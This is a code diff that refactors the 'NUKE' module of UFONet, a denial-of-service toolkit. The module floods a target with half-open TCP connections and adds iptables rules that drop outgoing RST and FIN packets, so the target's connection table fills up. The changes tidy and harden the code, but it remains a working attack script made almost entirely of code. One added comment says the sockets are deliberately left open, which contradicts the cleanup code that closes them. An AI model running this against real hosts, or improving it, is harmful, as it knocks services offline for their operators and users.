@@ -10,65 +10,126 @@ with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
 from core._target import target_host_port
-import sys, socket, select, os, time
-from urllib.parse import urlparse
+import ipaddress
+import socket
+import subprocess
+import sys
 
 # UFONet TCP Starvation (NUKE)
+
 def connect(ip, port):
-    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-    s.setblocking(0)
-    s.connect_ex((ip, port))
-    return s
+    """Create a non-blocking TCP connection attempt."""
+    sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    sock.setblocking(False)
+    sock.connect_ex((ip, port))
+    return sock
+
+
+def _iptables(rule, ip, port, flag):
+    """Run one iptables rule without invoking a shell."""
+    command = [
+        "iptables",
+        flag,
+        "OUTPUT",
+        "-d",
+        str(ip),
+        "-p",
+        "tcp",
+        "--dport",
+        str(port),
+        "--tcp-flags",
+        rule,
+        rule,
+        "-j",
+        "DROP",
+    ]
+    try:
+        result = subprocess.run(
+            command,
+            shell=False,
+            stdout=subprocess.DEVNULL,
+            stderr=subprocess.DEVNULL,
+            timeout=10,
+            check=False,
+        )
+        return result.returncode == 0
+    except (OSError, subprocess.SubprocessError):
+        return False
+
 
 def nukeize(ip, port, rounds):
-    n=0
-    try: # RFC793 will lacks an exception if reset is not sent
+    """Open bounded non-blocking connections and always restore host state."""
+    installed_rules = []
+    connections = {}
+    try:
+        parsed_ip = ipaddress.ip_address(ip)
+        if parsed_ip.version != 4:
+            print("[Error] [AI] [NUKE] Only IPv4 targets are supported -> [Skipping!]")
+            return
+        if not 1 <= int(port) <= 65535:
+            print("[Error] [AI] [NUKE] Invalid target port -> [Skipping!]")
+            return
+        rounds = max(1, min(int(rounds), 100000))
+
         if sys.platform.startswith("linux"):
-            import resource
             try:
-                resource.setrlimit(resource.RLIMIT_NOFILE, (100000, 100000)) # modify kernel ulimit to: 100000
+                import resource
+                resource.setrlimit(resource.RLIMIT_NOFILE, (100000, 100000))
             except (ValueError, OSError):
                 pass
-            os.system("iptables -A OUTPUT -d %s -p tcp --dport %d --tcp-flags RST RST -j DROP"%(ip, port)) # modify IPTABLES
-            os.system("iptables -A OUTPUT -d %s -p tcp --dport %d --tcp-flags FIN FIN -j DROP"%(ip, port))
-            epoll = select.epoll()
-        else:
-            epoll = None
-        connections = {}
-        for x in range (0,int(rounds)):
+            if _iptables("RST", ip, port, "-A"):
+                installed_rules.append(("RST", ip, port))
+            if _iptables("FIN", ip, port, "-A"):
+                installed_rules.append(("FIN", ip, port))
+
+        # The connections are deliberately left open: the starvation comes
+        # from the accumulated half-open sockets, not from completed
+        # handshakes.
+        for index in range(rounds):
             try:
-                n=n+1
-                s = connect(ip, port)
-                print("[Info] [AI] [NUKE] Firing 'nuke' ["+str(n)+"] -> [SHOCKING!]")
-                connections[s.fileno()] = s 
-                if epoll:
-                    epoll.register(s.fileno(), select.EPOLLOUT|select.EPOLLONESHOT)
+                sock = connect(ip, port)
+                connections[sock.fileno()] = sock
+                print("[Info] [AI] [NUKE] Firing 'nuke' [" + str(index + 1) + "] -> [SHOCKING!]")
             except Exception:
-                print("[Error] [AI] [NUKE] Failed to engage with 'nuke' ["+str(n)+"]")
-        if sys.platform.startswith("linux"):
-            os.system('iptables -D OUTPUT -d %s -p tcp --dport %d --tcp-flags FIN FIN -j DROP' %(ip, port)) # restore IPTABLES
-            os.system('iptables -D OUTPUT -d %s -p tcp --dport %d --tcp-flags RST RST -j DROP' %(ip, port))
+                print("[Error] [AI] [NUKE] Failed to engage with 'nuke' [" + str(index + 1) + "]")
     except Exception:
         print("[Error] [AI] [NUKE] Failing to engage... -> Is still target online? -> [Checking!]")
+    finally:
+        for sock in list(connections.values()):
+            try:
+                sock.close()
+            except OSError:
+                pass
+        for rule, rule_ip, rule_port in reversed(installed_rules):
+            _iptables(rule, rule_ip, rule_port, "-D")
+
 
 class NUKE(object):
     def attacking(self, target, rounds):
-        print("[Info] [AI] TCP Starvation (NUKE) is ready to fire: [" , rounds, "nukes ]")
+        print("[Info] [AI] TCP Starvation (NUKE) is ready to fire: [", rounds, "nukes ]")
         target, port = target_host_port(target)
         try:
             ip = socket.gethostbyname(target)
         except Exception:
             try:
                 import dns.resolver
-                r = dns.resolver.Resolver()
-                from core._dns_pool import random_resolvers; r.nameservers = random_resolvers(2)
+                resolver = dns.resolver.Resolver()
+                from core._dns_pool import random_resolvers
+                resolver.nameservers = random_resolvers(2)
+                from urllib.parse import urlparse
                 url = urlparse(target)
-                a = r.resolve(url.netloc, "A") # A record
-                for rd in a:
-                    ip = str(rd)
+                answers = resolver.resolve(url.netloc, "A")
+                for answer in answers:
+                    ip = str(answer)
+                    break
             except Exception:
                 ip = target
-        if ip == "127.0.0.1" or ip == "localhost":
+        try:
+            ipaddress.ip_address(ip)
+        except ValueError:
+            print("[Error] [AI] [NUKE] Target did not resolve to a valid IPv4 address -> [Skipping!]")
+            return
+        if ip == "127.0.0.1":
             print("[Info] [AI] [NUKE] Sending message '1/0 %====D 2 Ur ;-0' to 'localhost' -> [OK!]\n")
             return
-        nukeize(ip, port, rounds) # attack with NUKE using threading
+        nukeize(ip, port, rounds)
